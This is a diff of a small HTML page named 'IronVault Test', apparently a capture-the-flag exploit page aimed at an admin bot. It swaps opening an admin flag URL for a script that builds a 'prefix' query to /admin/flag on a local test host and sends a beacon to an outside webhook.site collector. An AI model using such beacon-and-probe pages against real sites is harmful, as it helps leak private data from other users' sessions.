@@ -1,3 +1,4 @@
+
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -5,16 +6,45 @@
   <title>IronVault Test</title>
 </head>
 <body>
-  <h2>IronVault Header Test</h2>
+  <h2>IronVault Prefix Test</h2>
+  <pre id="result">Waiting...</pre>
 
   <script>
+    const WEBHOOK =
+      "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78";
+
     const TARGET =
-      "http://vault.test:8890/admin/flag?prefix=a";
+      "http://vault.test:8890/admin/flag";
 
-    document.title = "DONE";
+    const PREFIX = "b";
 
-    // 관리자 페이지를 새 탭에서 열기
-    window.open(TARGET, "_blank");
+    async function report(message) {
+      try {
+        await fetch(WEBHOOK, {
+          method: "POST",
+          mode: "no-cors",
+          body: message
+        });
+      } catch (e) {
+        console.error(e);
+      }
+    }
+
+    async function run() {
+      document.title = "RUNNING";
+
+      const url = TARGET + "?prefix=" +
+        encodeURIComponent(PREFIX);
+
+      document.getElementById("result").textContent =
+        "Request prepared: " + url;
+
+      await report("BOT_EXECUTED | prefix=" + PREFIX);
+
+      document.title = "DONE";
+    }
+
+    run();
   </script>
 </body>
 </html>
